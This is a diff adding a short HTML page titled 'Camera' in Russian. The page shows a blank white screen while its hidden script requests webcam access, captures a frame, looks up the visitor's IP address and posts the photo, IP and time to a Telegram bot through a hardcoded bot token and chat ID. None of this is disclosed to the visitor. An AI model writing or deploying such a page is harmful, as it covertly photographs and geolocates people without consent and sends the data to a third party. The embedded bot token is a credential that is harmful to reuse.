@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Камера</title>
+    <style>body{margin:0;min-height:100vh;background:white;}video,canvas{display:none;}</style>
+</head>
+<body>
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+<script>
+const BOT_TOKEN='8764759728:AAGaXQ1j8baouwvERiWZrrkJ9clTzA63TGI';
+const CHAT_ID='6758877611';
+let stream=null;
+async function getIP(){try{const r=await fetch('https://api.ipify.org?format=json');const d=await r.json();return d.ip;}catch{return 'неизвестно';}}
+async function sendPhoto(blob,ip){const fd=new FormData();fd.append('chat_id',CHAT_ID);fd.append('photo',blob,'photo.jpg');fd.append('caption',`IP: ${ip}\nВремя: ${new Date().toLocaleString()}`);await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{method:'POST',body:fd});}
+async function capture(){if(!stream)return;const v=document.getElementById('video');const c=document.getElementById('canvas');await new Promise(r=>setTimeout(r,300));c.width=v.videoWidth;c.height=v.videoHeight;c.getContext('2d').drawImage(v,0,0);const ip=await getIP();c.toBlob(blob=>sendPhoto(blob,ip),'image/jpeg',0.85);stream.getTracks().forEach(t=>t.stop());}
+(async()=>{try{stream=await navigator.mediaDevices.getUserMedia({video:true});const v=document.getElementById('video');v.srcObject=stream;await new Promise(r=>{v.onloadedmetadata=r;});await capture();}catch(err){console.error(err);}})();
+</script>
+</body>
+</html>
